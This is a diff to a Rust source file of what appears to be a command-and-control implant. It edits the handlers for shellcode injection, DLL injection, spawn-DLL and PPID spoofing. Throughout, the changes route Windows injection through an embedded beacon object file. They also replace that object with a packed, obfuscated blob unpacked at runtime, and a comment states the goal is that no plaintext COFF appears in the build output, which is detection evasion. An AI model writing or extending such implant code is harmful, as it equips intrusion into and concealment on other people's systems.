@@ -1,17 +1,29 @@
 //! Process injection, DLL loading, and PPID spoofing handlers.
+//!
+//! Windows 构建只走内联执行；原生注入实现仅非 Windows 构建使用，
+//! 因此 Windows 非测试构建会触发 dead_code 警告，这里按模块显式放行。
+#![cfg_attr(windows, allow(dead_code))]
 
-use red_cell_common::demon::{DemonCommand, DemonInjectError, DemonInjectWay};
-use tracing::{debug, info, warn};
+#[cfg(not(windows))]
+use red_cell_common::demon::DemonInjectWay;
+use red_cell_common::demon::{DemonCommand, DemonInjectError};
+#[cfg(not(windows))]
+use tracing::debug;
+use tracing::{info, warn};
 
 use crate::config::SpecterConfig;
 
-use super::{
-    DispatchResult, Response, error_output_response, parse_bytes_le, parse_u32_le, write_u32_le,
-};
+#[cfg(not(windows))]
+use super::parse_bytes_le;
+use super::{DispatchResult, Response, error_output_response, parse_u32_le, write_u32_le};
 
 /// `bofs/inject/inject.c` 编译出的 COFF 目标文件，仅 Windows 参与编译。
 #[cfg(windows)]
-const INJECT_BOF_OBJECT: &[u8] = include_bytes!("../../bofs/inject/inject.o");
+const INJECT_BOF_PACKED: &[u8] = include_bytes!(concat!(env!("OUT_DIR"), "/inject.o.obf"));
+/// 打包态目标文件；首次使用时解包并缓存，产物里不出现 COFF 明文。
+#[cfg(windows)]
+static INJECT_BOF_OBJECT: std::sync::LazyLock<Vec<u8>> =
+    std::sync::LazyLock::new(|| crate::bof_blob::unpack(INJECT_BOF_PACKED));
 
 /// 注入类 BOF 的选择字段：`CommandInjectDll`（22）。
 #[cfg(windows)]
@@ -25,7 +37,7 @@ const INJECT_SELECTOR_SHELLCODE: u32 = 24;
 #[cfg(windows)]
 const INJECT_SELECTOR_SPAWN_DLL: u32 = 26;
 
-/// 用 BOF 跑一次注入类命令；`None` 表示应当回落原生实现。
+/// 用 BOF 跑一次注入类命令；失败直接返回错误，不再回落原生实现。
 ///
 /// 注入三兄弟（24 / 22 / 26）共用同一支 BOF，靠前置的 `selector` 区分；
 /// `command` 只决定分片挂在哪个命令号下，正文永远是 `[status u32]`。
@@ -35,29 +47,21 @@ fn run_inject_bof(
     payload: &[u8],
     request_id: u32,
     command: DemonCommand,
-) -> Option<DispatchResult> {
-    use super::chunk_bof::{ChunkedBofOutcome, run_once};
+) -> DispatchResult {
+    use super::chunk_bof::run_once;
 
     let mut args = Vec::with_capacity(4 + payload.len());
     args.extend_from_slice(&selector.to_le_bytes());
     args.extend_from_slice(payload);
 
-    match run_once(INJECT_BOF_OBJECT, &args, request_id) {
-        ChunkedBofOutcome::Unavailable => {
-            debug!("Injection: BOF 加载器不可用，回落原生实现");
-            None
-        }
-        ChunkedBofOutcome::Failed(message) => {
-            warn!(%message, "Injection: BOF 执行异常，回落原生实现");
-            None
-        }
-        ChunkedBofOutcome::Chunks(chunks) if chunks.is_empty() => {
-            warn!("Injection: BOF 未产出任何分片，回落原生实现");
-            None
-        }
-        ChunkedBofOutcome::Chunks(chunks) => Some(DispatchResult::MultiRespond(
+    match run_once(&INJECT_BOF_OBJECT, &args, request_id) {
+        Ok(chunks) => DispatchResult::MultiRespond(
             chunks.into_iter().map(|chunk| Response::new(command, chunk)).collect(),
-        )),
+        ),
+        Err(message) => {
+            warn!(%message, "Injection: 内联执行失败");
+            error_output_response(&format!("Injection: 内联执行失败：{message}"))
+        }
     }
 }
 
@@ -111,19 +115,25 @@ pub(super) fn handle_proc_ppid_spoof(payload: &[u8], config: &mut SpecterConfig)
 ///
 /// Outgoing payload (LE): `[status: u32]`
 pub(super) fn handle_inject_shellcode(payload: &[u8], request_id: u32) -> DispatchResult {
-    // 先走 BOF：加载器不可用或 BOF 零分片时自动回落下面的原生实现。
+    // 只走内联执行：失败直接报错，不再回落原生实现。
     #[cfg(windows)]
-    if let Some(result) = run_inject_bof(
-        INJECT_SELECTOR_SHELLCODE,
-        payload,
-        request_id,
-        DemonCommand::CommandInjectShellcode,
-    ) {
-        return result;
+    {
+        run_inject_bof(
+            INJECT_SELECTOR_SHELLCODE,
+            payload,
+            request_id,
+            DemonCommand::CommandInjectShellcode,
+        )
     }
     #[cfg(not(windows))]
-    let _ = request_id;
+    {
+        handle_inject_shellcode_native(payload)
+    }
+}
 
+/// 仅非 Windows 构建使用的原生注入实现。
+#[cfg(not(windows))]
+fn handle_inject_shellcode_native(payload: &[u8]) -> DispatchResult {
     let mut offset = 0;
 
     let way_raw = match parse_u32_le(payload, &mut offset) {
@@ -224,16 +234,20 @@ pub(super) fn handle_inject_shellcode(payload: &[u8], request_id: u32) -> Dispat
 ///
 /// Outgoing payload (LE): `[status: u32]`
 pub(super) fn handle_inject_dll(payload: &[u8], request_id: u32) -> DispatchResult {
-    // 先走 BOF：加载器不可用或 BOF 零分片时自动回落下面的原生实现。
+    // 只走内联执行：失败直接报错，不再回落原生实现。
     #[cfg(windows)]
-    if let Some(result) =
-        run_inject_bof(INJECT_SELECTOR_DLL, payload, request_id, DemonCommand::CommandInjectDll)
     {
-        return result;
+        run_inject_bof(INJECT_SELECTOR_DLL, payload, request_id, DemonCommand::CommandInjectDll)
     }
     #[cfg(not(windows))]
-    let _ = request_id;
+    {
+        handle_inject_dll_native(payload)
+    }
+}
 
+/// 仅非 Windows 构建使用的原生 DLL 注入实现。
+#[cfg(not(windows))]
+fn handle_inject_dll_native(payload: &[u8]) -> DispatchResult {
     let mut offset = 0;
 
     let technique = match parse_u32_le(payload, &mut offset) {
@@ -315,19 +329,25 @@ pub(super) fn handle_inject_dll(payload: &[u8], request_id: u32) -> DispatchResu
 ///
 /// Outgoing payload (LE): `[status: u32]`
 pub(super) fn handle_spawn_dll(payload: &[u8], request_id: u32) -> DispatchResult {
-    // 先走 BOF：加载器不可用或 BOF 零分片时自动回落下面的原生实现。
+    // 只走内联执行：失败直接报错，不再回落原生实现。
     #[cfg(windows)]
-    if let Some(result) = run_inject_bof(
-        INJECT_SELECTOR_SPAWN_DLL,
-        payload,
-        request_id,
-        DemonCommand::CommandSpawnDll,
-    ) {
-        return result;
+    {
+        run_inject_bof(
+            INJECT_SELECTOR_SPAWN_DLL,
+            payload,
+            request_id,
+            DemonCommand::CommandSpawnDll,
+        )
     }
     #[cfg(not(windows))]
-    let _ = request_id;
+    {
+        handle_spawn_dll_native(payload)
+    }
+}
 
+/// 仅非 Windows 构建使用的原生 SpawnDll 实现。
+#[cfg(not(windows))]
+fn handle_spawn_dll_native(payload: &[u8]) -> DispatchResult {
     let mut offset = 0;
 
     let loader = match parse_bytes_le(payload, &mut offset) {
